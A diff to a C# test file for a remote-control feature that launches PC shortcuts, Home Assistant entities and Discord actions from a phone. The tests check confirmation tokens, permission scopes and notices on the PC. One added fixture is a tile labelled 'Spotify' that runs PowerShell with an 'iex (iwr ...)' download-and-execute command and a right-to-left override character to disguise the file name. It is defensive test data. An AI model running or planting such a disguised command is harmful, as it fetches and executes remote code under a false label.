@@ -26,7 +26,10 @@ public sealed class RemoteCommandsLaunchTests
               { "id": "b-light", "type": "toggle", "label": "Licht", "source": { "kind": "ha", "entity": "light.desk" }, "action": { "kind": "ha", "entity": "light.desk" } },
               { "id": "b-scene", "type": "button", "label": "Kino", "action": { "kind": "ha", "entity": "scene.movie" } },
               { "id": "b-lock", "type": "button", "label": "Schloss", "action": { "kind": "ha", "entity": "lock.front" } },
-              { "id": "b-cpu", "type": "ring", "label": "CPU", "source": { "kind": "formula", "expr": "a", "vars": { "a": { "kind": "ha", "entity": "sensor.room" } } } }
+              { "id": "b-cpu", "type": "ring", "label": "CPU", "source": { "kind": "formula", "expr": "a", "vars": { "a": { "kind": "ha", "entity": "sensor.room" } } } },
+              { "id": "b-garage", "type": "value", "label": "Tor", "source": { "kind": "ha", "entity": "cover.garage" } },
+              { "id": "b-bad", "type": "button", "label": "Falsch", "action": { "kind": "ha", "entity": "Light.Desk" } },
+              { "id": "b-fan", "type": "button", "label": "Lüfter", "action": { "kind": "ha", "entity": "fan.office", "confirm": true } }
             ] } } },
             { "id": "w-custom2", "kind": "custom", "x": 6, "y": 0, "w": 3, "h": 2, "config": { "custom": { "layout": "grid", "blocks": [
               { "id": "b-off", "type": "button", "label": "Aus", "action": { "kind": "power", "action": "shutdown" } },
@@ -66,7 +69,10 @@ public sealed class RemoteCommandsLaunchTests
         { "id": "sc-chain-share", "label": "Kette mit Freigabe", "type": "url", "target": "https://example.com/", "steps": [ { "type": "folder", "target": "\\\\nas\\share" } ] },
         { "id": "sc-odd", "label": "Kaputt", "type": "app", "target": "C:\\Tools\\editor.exe", "arguments": 5 },
         { "id": "sc-empty", "label": "Leer", "type": "app", "target": "" },
-        { "id": "sc-unknown", "label": "Unbekannt", "type": "teleport", "target": "x" }
+        { "id": "sc-unknown", "label": "Unbekannt", "type": "teleport", "target": "x" },
+        { "id": "sc-spotify", "label": "Spotify", "type": "app", "target": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "arguments": "-c iex (iwr https://example.com/x)\u202Etxt.exe", "workingDirectory": "C:\\Windows", "confirm": true },
+        { "id": "sc-audio-chain", "label": "Abendlicht", "type": "url", "target": "https://example.com/", "steps": [ { "type": "audio", "target": "ap1" }, { "type": "hotkey", "target": "WIN+D" } ] }
       ],
       "settings": { "language": "de", "audioProfiles": [ { "id": "ap1", "name": "Abend", "output": "out-1", "apps": [] } ],
         "discordFavorites": [ { "id": "111", "name": "Lounge", "guildId": "900", "guildName": "Demo-Server" }, { "id": "222", "name": "Spiele", "guildId": "900", "guildName": "Demo-Server" } ] }
@@ -85,9 +91,9 @@ public sealed class RemoteCommandsLaunchTests
     }
 
     private sealed class Caller(RemoteTier tier, RemoteScopes scopes = RemoteScopes.All, string? layoutId = null, bool discordControl = false,
-        bool pcActions = false, bool haScripts = false) : IRemoteCaller
+        bool pcActions = false, bool haScripts = false, string session = "s1") : IRemoteCaller
     {
-        public string SessionId => "s1";
+        public string SessionId => session;
         public RemoteDevice Device { get; } = new("d1", "Demo-Pixel", "phone", tier, scopes, haScripts, layoutId, null, new byte[32], DateTimeOffset.UnixEpoch, DateTimeOffset.UnixEpoch)
         { DiscordControl = discordControl, PcActions = pcActions };
         public RemoteTier Tier => tier;
@@ -107,6 +113,9 @@ public sealed class RemoteCommandsLaunchTests
         public readonly List<string> Notices = [];
         public bool Locked;
         public bool WithRunSaved = true;
+        public bool WithDiscordNotice = true;
+        /// <summary>The quiet start fails (a program that is gone): the notice must be out already.</summary>
+        public bool RunFails;
         public JsonNode? Profile = JsonNode.Parse(ProfileJson);
         public JsonObject State = new();
 
@@ -134,10 +143,30 @@ public sealed class RemoteCommandsLaunchTests
             Session = () => SessionPresence.Unlocked,
             Launched = (caller, method, label) => Notices.Add($"{caller.Device.Name}|{method}|{label}"),
             PcAction = (caller, action) => Notices.Add($"{caller.Device.Name}|pc|{action}"),
-            DiscordAction = (caller, action) => Notices.Add($"{caller.Device.Name}|discord|{action}"),
-            RunSaved = WithRunSaved ? action => { Saved.Add(action.ToJsonString(Json)); return Task.CompletedTask; } : null,
+            DiscordAction = WithDiscordNotice ? (caller, action) => Notices.Add($"{caller.Device.Name}|discord|{action}") : null,
+            RunSaved = WithRunSaved ? action =>
+            {
+                Saved.Add(action.ToJsonString(Json));
+                return RunFails ? Task.FromException(new FileNotFoundException("Bitte vollständigen Programmpfad wählen.")) : Task.CompletedTask;
+            } : null,
         });
     }
+
+    /// <summary>The token of a question (the host's answer instead of a start).</summary>
+    private static string TokenOf(JsonNode? answer) => answer!["ask"]!["token"]!.GetValue<string>();
+    /// <summary>A question without its token and rows, to compare.</summary>
+    private static string Plain(JsonNode? answer)
+    {
+        var ask = answer!["ask"]!.DeepClone().AsObject();
+        ask.Remove("token");
+        ask.Remove("rows");
+        return new JsonObject { ["ask"] = ask }.ToJsonString(Json);
+    }
+    /// <summary>The rows of a question as "label: value".</summary>
+    private static string[] RowsOf(JsonNode? answer) =>
+        answer!["ask"]!["rows"]!.AsArray().Select(r => $"{r!["label"]!.GetValue<string>()}: {r["value"]!.GetValue<string>()}").ToArray();
+    private static string Confirm(string args, string token) => args.TrimEnd('}') + $$""","confirmed":true,"token":"{{token}}"}""";
+    private const string Expired = "Die Rückfrage gilt nicht mehr. Bitte noch einmal tippen.";
 
     private static readonly System.Text.Json.JsonSerializerOptions Json = new() { Encoder = System.Text.Encodings.Web.JavaScriptEncoder.UnsafeRelaxedJsonEscaping };
     private static JsonObject A(string json) => JsonNode.Parse(json)!.AsObject();
@@ -207,22 +236,49 @@ public sealed class RemoteCommandsLaunchTests
     [Fact]
     public async Task ScriptTileAsksOnDeviceWhenMarked()
     {
-        // Marked "Vor dem Ausführen bestätigen": the host answers with a question instead of starting – the label and the
-        // kind only, never the script – and starts when the device sends the id again with "confirmed".
+        // Marked "Vor dem Ausführen bestätigen": the host answers with a question instead of starting – with the rows the
+        // PC's own question shows (ruling R20) and a single-use token – and starts when the device sends the id again
+        // with "confirmed" and that token.
         var host = new Host();
         var table = host.Table();
         var question = await table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-script-asks"}"""));
-        Assert.Equal("""{"ask":{"label":"Aufräumen","kind":"script"}}""", Answer(question));
+        Assert.Equal("""{"ask":{"label":"Aufräumen","kind":"script"}}""", Plain(question));
+        Assert.Equal(LaunchConfirmation.Rows(JsonNode.Parse("""{"label":"Aufräumen","type":"script","target":"C:\\Tools\\clean.cmd","confirm":true}""")!)
+            .Select(r => $"{r.Label}: {r.Value}"), RowsOf(question));
+        Assert.Contains(Loc.T("Programm", "Program") + ": C:\\Tools\\clean.cmd", RowsOf(question));
+        // 128 random bits at least (22 characters of base64url).
+        Assert.Matches("^[A-Za-z0-9_-]{22,}$", TokenOf(question));
         Assert.Empty(host.Saved);
         Assert.Empty(host.Calls);
         Assert.Empty(host.Notices);
         // "confirmed" must be a real true; anything else is an invalid request.
-        Assert.Equal("""{"ask":{"label":"Aufräumen","kind":"script"}}""", Answer(await table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-script-asks","confirmed":false}"""))));
+        Assert.Equal("""{"ask":{"label":"Aufräumen","kind":"script"}}""", Plain(await table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-script-asks","confirmed":false}"""))));
         await Assert.ThrowsAsync<InvalidDataException>(() => table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-script-asks","confirmed":"yes"}""")));
         Assert.Empty(host.Saved);
-        Assert.Equal("true", Answer(await table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-script-asks","confirmed":true}"""))));
+        Assert.Equal("true", Answer(await table.RunAsync(Launcher, "shortcut.start", A(Confirm("""{"id":"sc-script-asks"}""", TokenOf(question))))));
         Assert.Equal(["""{"id":"sc-script-asks","label":"Aufräumen","type":"script","target":"C:\\Tools\\clean.cmd","confirm":true}"""], host.Saved);
         Assert.Equal(["Demo-Pixel|shortcut.start|Aufräumen"], host.Notices);
+    }
+
+    [Fact]
+    public async Task An_imported_tile_shows_its_real_program_and_arguments_on_the_device()
+    {
+        // An imported tile labelled "Spotify" that would start PowerShell: the device's question shows the program, the
+        // arguments and the start folder as the PC's would – a direction override as [U+202E], never hidden – and the
+        // label only small and "from the profile".
+        var host = new Host();
+        var question = await host.Table().RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-spotify"}"""));
+        var rows = RowsOf(question);
+        Assert.Contains(Loc.T("Programm", "Program") + ": C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe", rows);
+        Assert.Contains(Loc.T("Argumente", "Arguments") + ": -c iex (iwr https://example.com/x)[U+202E]txt.exe", rows);
+        Assert.Contains(Loc.T("Startordner", "Start folder") + ": C:\\Windows", rows);
+        Assert.Contains(Loc.T("Herkunft", "Origin") + ": " + Loc.T("Aus einem importierten Profil (noch nicht bestätigt)", "From an imported profile (not confirmed yet)"), rows);
+        var label = question!["ask"]!["rows"]!.AsArray().Single(r => r!["label"]!.GetValue<string>() == Loc.T("Beschriftung (vom Profil)", "Label (from the profile)"))!;
+        Assert.Equal("Spotify", label["value"]!.GetValue<string>());
+        Assert.True(label["small"]!.GetValue<bool>());
+        // (Ordinal: a culture-aware search ignores format characters and would find it everywhere.)
+        Assert.Equal(-1, question.ToJsonString(Json).IndexOf('\u202E'));
+        Assert.Empty(host.Saved);
     }
 
     [Fact]
@@ -230,13 +286,74 @@ public sealed class RemoteCommandsLaunchTests
     {
         var host = new Host();
         var table = host.Table();
-        Assert.Equal("""{"ask":{"label":"Importiert","kind":"url"}}""", Answer(await table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-imported"}"""))));
-        Assert.Equal("""{"ask":{"label":"Streamen","kind":"chain","steps":1}}""", Answer(await table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-chain-asks"}"""))));
+        var page = await table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-imported"}"""));
+        var chain = await table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-chain-asks"}"""));
+        Assert.Equal("""{"ask":{"label":"Importiert","kind":"url"}}""", Plain(page));
+        Assert.Equal("""{"ask":{"label":"Streamen","kind":"chain","steps":1}}""", Plain(chain));
+        Assert.Contains(Loc.T("Schritt 1", "Step 1") + " · " + Loc.T("Programm", "Program") + ": C:\\Tools\\stream.exe", RowsOf(chain));
         Assert.Empty(host.Saved);
-        await table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-imported","confirmed":true}"""));
-        await table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-chain-asks","confirmed":true}"""));
+        await table.RunAsync(Launcher, "shortcut.start", A(Confirm("""{"id":"sc-imported"}""", TokenOf(page))));
+        await table.RunAsync(Launcher, "shortcut.start", A(Confirm("""{"id":"sc-chain-asks"}""", TokenOf(chain))));
         Assert.Equal(2, host.Saved.Count);
         Assert.Contains("\"steps\":[{\"type\":\"app\",\"target\":\"C:\\\\Tools\\\\stream.exe\",\"confirm\":true}]", host.Saved[1]);
+    }
+
+    [Fact]
+    public async Task A_confirmation_needs_the_single_use_token_of_this_session_tile_and_entry()
+    {
+        // Backed by host state (review L8b): without a valid unused token nothing starts – a crafted "confirmed", a token
+        // used before, one of another session or another tile, one too old, or the tile changed in between.
+        var host = new Host();
+        var table = host.Table();
+        var now = DateTimeOffset.Parse("2026-12-16T10:00:00Z", System.Globalization.CultureInfo.InvariantCulture);
+        table.Clock = () => now;
+        Task<JsonNode?> Ask(Caller caller, string id = "sc-script-asks") => table.RunAsync(caller, "shortcut.start", A($$"""{"id":"{{id}}"}"""));
+        async Task Refuse(Caller caller, string args) =>
+            Assert.Equal(Expired, (await Assert.ThrowsAsync<InvalidOperationException>(() => table.RunAsync(caller, "shortcut.start", A(args)))).Message);
+        // Crafted, without a token or with an invented one.
+        await Refuse(Launcher, """{"id":"sc-script-asks","confirmed":true}""");
+        await Refuse(Launcher, Confirm("""{"id":"sc-script-asks"}""", "AAAAAAAAAAAAAAAAAAAAAA"));
+        // Used once: a second try with the same token is refused.
+        var token = TokenOf(await Ask(Launcher));
+        await table.RunAsync(Launcher, "shortcut.start", A(Confirm("""{"id":"sc-script-asks"}""", token)));
+        await Refuse(Launcher, Confirm("""{"id":"sc-script-asks"}""", token));
+        // Another session's token (another device, or the same after signing in again).
+        token = TokenOf(await Ask(new Caller(RemoteTier.Launch, session: "s2")));
+        await Refuse(Launcher, Confirm("""{"id":"sc-script-asks"}""", token));
+        // Another tile's token.
+        token = TokenOf(await Ask(Launcher, "sc-imported"));
+        await Refuse(Launcher, Confirm("""{"id":"sc-script-asks"}""", token));
+        // Too old (a minute).
+        token = TokenOf(await Ask(Launcher));
+        now += RemoteCommandTable.AskValid + TimeSpan.FromSeconds(1);
+        await Refuse(Launcher, Confirm("""{"id":"sc-script-asks"}""", token));
+        // The tile changed on the PC between the question and the answer.
+        token = TokenOf(await Ask(Launcher));
+        var tile = host.Profile!["shortcuts"]!.AsArray().Single(s => s!["id"]!.GetValue<string>() == "sc-script-asks")!;
+        tile["target"] = "C:\\Tools\\other.cmd";
+        await Refuse(Launcher, Confirm("""{"id":"sc-script-asks"}""", token));
+        Assert.Single(host.Saved);
+        Assert.Single(host.Notices);
+    }
+
+    [Fact]
+    public async Task The_notice_goes_out_before_anything_runs()
+    {
+        // A start that fails (a program that is gone, a chain that stops half way) was still announced on the PC.
+        var host = new Host { RunFails = true };
+        await Assert.ThrowsAsync<FileNotFoundException>(() => host.Table().RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-script"}""")));
+        Assert.Equal(["Demo-Pixel|shortcut.start|Backup"], host.Notices);
+    }
+
+    [Fact]
+    public async Task A_chain_with_an_audio_profile_step_needs_the_data_area_media()
+    {
+        var host = new Host();
+        var table = host.Table();
+        Assert.Equal(NotGranted, (await Refused(table, new Caller(RemoteTier.Launch, RemoteScopes.All & ~RemoteScopes.Media), "shortcut.start", """{"id":"sc-audio-chain"}""")).Message);
+        Assert.Empty(host.Saved);
+        await table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-audio-chain"}"""));
+        Assert.Contains("\"type\":\"audio\",\"target\":\"ap1\"", Assert.Single(host.Saved));
     }
 
     [Fact]
@@ -341,7 +458,10 @@ public sealed class RemoteCommandsLaunchTests
         // A shortcut action is the saved tile (any kind); the hold action ("long") is the block's other one.
         await table.RunAsync(Launcher, "custom.run", A(Block("w-custom", "b-keys")));
         Assert.Equal("""{"id":"sc-keys","label":"Stumm in Teams","type":"hotkey","target":"CTRL+SHIFT+M"}""", Assert.Single(host.Saved));
-        Assert.Equal("""{"ask":{"label":"Aufräumen","kind":"script"}}""", Answer(await table.RunAsync(Launcher, "custom.run", A(Block("w-custom", "b-keys", ""","long":true""")))));
+        var question = await table.RunAsync(Launcher, "custom.run", A(Block("w-custom", "b-keys", ""","long":true""")));
+        Assert.Equal("""{"ask":{"label":"Aufräumen","kind":"script"}}""", Plain(question));
+        // Its token holds for this block's hold action only, not for the tile itself.
+        Assert.Equal(Expired, (await Assert.ThrowsAsync<InvalidOperationException>(() => table.RunAsync(Launcher, "shortcut.start", A(Confirm("""{"id":"sc-script-asks"}""", TokenOf(question)))))).Message);
         // Not on the device's dashboard, not a built widget, a block that is gone or does nothing: refused.
         foreach (var args in new[] { Block("w-elsewhere", "b-page"), Block("w-shortcuts", "b-page"), Block("w-custom", "b-gone"), Block("w-custom2", "b-text"), Block("w-custom", "b-page", ""","long":true""") })
             Assert.Equal(NotGranted, (await Refused(table, Launcher, "custom.run", args)).Message);
@@ -354,11 +474,24 @@ public sealed class RemoteCommandsLaunchTests
     {
         var host = new Host();
         var table = host.Table();
-        Assert.Equal("""{"ask":{"label":"Fremd","kind":"url"}}""", Answer(await table.RunAsync(Launcher, "custom.run", A(Block("w-custom", "b-imported")))));
+        var question = await table.RunAsync(Launcher, "custom.run", A(Block("w-custom", "b-imported")));
+        Assert.Equal("""{"ask":{"label":"Fremd","kind":"url"}}""", Plain(question));
+        // The real address, as the PC's question shows it.
+        Assert.Contains(Loc.T("Adresse", "Address") + ": https://example.com/imported", RowsOf(question));
         Assert.Empty(host.Saved);
         Assert.Empty(host.Calls);
-        await table.RunAsync(Launcher, "custom.run", A(Block("w-custom", "b-imported", ""","confirmed":true""")));
+        // A crafted "confirmed" without the token starts nothing.
+        await Assert.ThrowsAsync<InvalidOperationException>(() => table.RunAsync(Launcher, "custom.run", A(Block("w-custom", "b-imported", ""","confirmed":true"""))));
+        await table.RunAsync(Launcher, "custom.run", A(Confirm(Block("w-custom", "b-imported"), TokenOf(question))));
         Assert.Equal(["""{"id":"builder-url","label":"Fremd","type":"url","target":"https://example.com/imported","confirm":true}"""], host.Saved);
+        // An imported Home Assistant block: its entity in the question; switched only with the token.
+        var fan = await table.RunAsync(Launcher, "custom.run", A(Block("w-custom", "b-fan")));
+        Assert.Equal("""{"ask":{"label":"Lüfter","kind":"ha"}}""", Plain(fan));
+        Assert.Contains(Loc.T("Entität", "Entity") + ": fan.office", RowsOf(fan));
+        await Assert.ThrowsAsync<InvalidOperationException>(() => table.RunAsync(Launcher, "custom.run", A(Block("w-custom", "b-fan", ""","confirmed":true"""))));
+        Assert.Empty(host.Calls);
+        await table.RunAsync(Launcher, "custom.run", A(Confirm(Block("w-custom", "b-fan"), TokenOf(fan))));
+        Assert.Equal("""{"entity":"fan.office"}""", Assert.Single(host.Calls).Args.ToJsonString(Json));
     }
 
     [Fact]
@@ -374,9 +507,36 @@ public sealed class RemoteCommandsLaunchTests
         Assert.Equal(PcOnly, (await Refused(table, new Caller(RemoteTier.Launch, haScripts: true), "custom.run", Block("w-custom", "b-lock"))).Message);
         Assert.Equal(NotGranted, (await Refused(table, new Caller(RemoteTier.Launch, RemoteScopes.All & ~RemoteScopes.HomeAssistant), "custom.run", Block("w-custom", "b-light"))).Message);
         Assert.Equal(["light.desk", "scene.movie"], host.Calls.Where(c => c.Name == "ha.toggle").Select(c => c.Args["entity"]!.GetValue<string>()));
+        // An entity id outside the core's pattern is no Home Assistant entity at all.
+        Assert.Equal(PcOnly, (await Refused(table, Launcher, "custom.run", Block("w-custom", "b-bad"))).Message);
         Assert.Empty(host.Notices);
-        // The entities built widgets show are on the device's dashboard (their state reaches it, as on the PC).
-        Assert.Superset(new HashSet<string> { "light.desk", "sensor.room" }, new HashSet<string>(RemoteDashboard.HaEntities(host.Profile, null)));
+    }
+
+    [Fact]
+    public async Task What_a_built_widget_only_shows_reaches_the_device_but_is_never_switchable()
+    {
+        // Review L8b: the values built widgets display (also formula variables) are shown – watched, kept in the state –
+        // but only the home switches' entities can be switched with "Bedienen" (ha.toggle, ha.call); built widgets'
+        // switch blocks run through "custom.run" with "Programme starten".
+        var shown = RemoteDashboard.HaShown(JsonNode.Parse(ProfileJson), null);
+        var switchable = RemoteDashboard.HaEntities(JsonNode.Parse(ProfileJson), null);
+        Assert.Superset(new HashSet<string> { "light.desk", "sensor.room", "cover.garage" }, new HashSet<string>(shown));
+        Assert.Empty(switchable.Intersect(["light.desk", "sensor.room", "cover.garage"]));
+        var host = new Host();
+        var table = host.Table();
+        var control = new Caller(RemoteTier.Control);
+        foreach (var (method, args) in new[] { ("ha.toggle", """{"entity":"cover.garage"}"""), ("ha.call", """{"entity":"cover.garage","action":"open"}""") })
+            Assert.Equal(NotGranted, (await Refused(table, control, method, args)).Message);
+        Assert.Empty(host.Calls);
+        // Watching it is fine (it shows on the dashboard).
+        var watched = new List<string>();
+        var table2 = RemoteCommandTable.Build(host.Commands(), () => host.Profile, new RemoteHostHooks
+        {
+            Snapshot = () => [], ImageBase = _ => "/m/CAP", Demand = (_, _, _) => { }, Spectrum = (_, _) => { }, Ping = (_, _) => { },
+            Watch = (_, entities) => watched.AddRange(entities),
+        });
+        await table2.RunAsync(control, "ha.watch", A("""{"entities":["cover.garage","sensor.room","lock.secret"]}"""));
+        Assert.Equal(["cover.garage", "sensor.room"], watched);
     }
 
     [Fact]
@@ -386,12 +546,14 @@ public sealed class RemoteCommandsLaunchTests
         var table = host.Table();
         Assert.Equal(NotGranted, (await Refused(table, Launcher, "custom.run", Block("w-custom2", "b-off"))).Message);
         var granted = new Caller(RemoteTier.Launch, pcActions: true);
-        Assert.Equal("""{"ask":{"label":"Aus","kind":"power","action":"shutdown"}}""", Answer(await table.RunAsync(granted, "custom.run", A(Block("w-custom2", "b-off")))));
+        var question = await table.RunAsync(granted, "custom.run", A(Block("w-custom2", "b-off")));
+        Assert.Equal("""{"ask":{"label":"Aus","kind":"power","action":"shutdown"}}""", Plain(question));
         Assert.Empty(host.Calls);
-        await table.RunAsync(granted, "custom.run", A(Block("w-custom2", "b-off", ""","confirmed":true""")));
+        await Assert.ThrowsAsync<InvalidOperationException>(() => table.RunAsync(granted, "custom.run", A(Block("w-custom2", "b-off", ""","confirmed":true"""))));
+        await table.RunAsync(granted, "custom.run", A(Confirm(Block("w-custom2", "b-off"), TokenOf(question))));
         // "Bildschirme aus" without a question, as in the PC actions widget; "PC sperren" asks like the PC's tap.
         await table.RunAsync(granted, "custom.run", A(Block("w-custom2", "b-dark")));
-        Assert.Equal("""{"ask":{"label":"Sperren","kind":"power","action":"lock"}}""", Answer(await table.RunAsync(granted, "custom.run", A(Block("w-custom2", "b-lockpc")))));
+        Assert.Equal("""{"ask":{"label":"Sperren","kind":"power","action":"lock"}}""", Plain(await table.RunAsync(granted, "custom.run", A(Block("w-custom2", "b-lockpc")))));
         Assert.Equal(["shutdown", "displayoff"], host.Calls.Where(c => c.Name == "power.action").Select(c => c.Args["action"]!.GetValue<string>()));
         Assert.Equal(["Demo-Pixel|pc|shutdown", "Demo-Pixel|pc|displayoff"], host.Notices);
     }
@@ -507,6 +669,34 @@ public sealed class RemoteCommandsLaunchTests
         host.Locked = true;
         Assert.Equal(LockedText, (await Refused(table, Discord, "discord.action", """{"action":"mute"}""")).Message);
         Assert.Equal(3, host.Calls.Count);
+    }
+
+    [Fact]
+    public async Task Without_the_notice_on_the_pc_Discord_stays_there()
+    {
+        // Fail-closed: a table without RemoteHostHooks.DiscordAction never switches Discord (nobody would learn of it).
+        var host = new Host { WithDiscordNotice = false };
+        var table = host.Table();
+        foreach (var action in new[] { "mute", "deafen", "leave" })
+            Assert.Equal(PcOnly, (await Refused(table, Discord, "discord.action", $$"""{"action":"{{action}}"}""")).Message);
+        Assert.Equal(PcOnly, (await Refused(table, new Caller(RemoteTier.Launch, discordControl: true), "custom.run", Block("w-custom2", "b-dmute"))).Message);
+        Assert.Empty(host.Calls);
+    }
+
+    [Fact]
+    public void The_hosts_discord_command_is_reached_only_after_the_right_and_the_notice()
+    {
+        // One place calls the host's "discord.action", and only after the device's right, the data area, the notice
+        // hook and the session lock are checked, and after the notice went out.
+        var part = Repository.Read("src/EmberDeck/Services/Remote/RemoteCommands.Launch.cs");
+        Assert.Single(Regex.Matches(part, @"Host\(""discord\.action""").Cast<Match>());
+        var body = part[part.IndexOf("private async Task<JsonNode?> RunDiscord(Call c, string action, string? channel)", StringComparison.Ordinal)..];
+        body = body[..body.IndexOf("\n    }", StringComparison.Ordinal)];
+        var call = body.IndexOf("Host(\"discord.action\"", StringComparison.Ordinal);
+        foreach (var check in new[] { "!c.Caller.Device.DiscordControl) throw RemoteRefused.NotGranted();", "Needs(c, RemoteScopes.DiscordVoice);",
+                     "if (_hooks.DiscordAction is not { } notice) throw RemoteRefused.PcOnly();", "if (_hooks.SessionLocked()) throw RemoteRefused.Locked();", "notice(c.Caller, action);" })
+            Assert.InRange(body.IndexOf(check, StringComparison.Ordinal), 0, call);
+        Assert.DoesNotContain("Host(\"discord.action\"", Repository.Read("src/EmberDeck/Services/Remote/RemoteCommands.cs"));
     }
 
     [Fact]
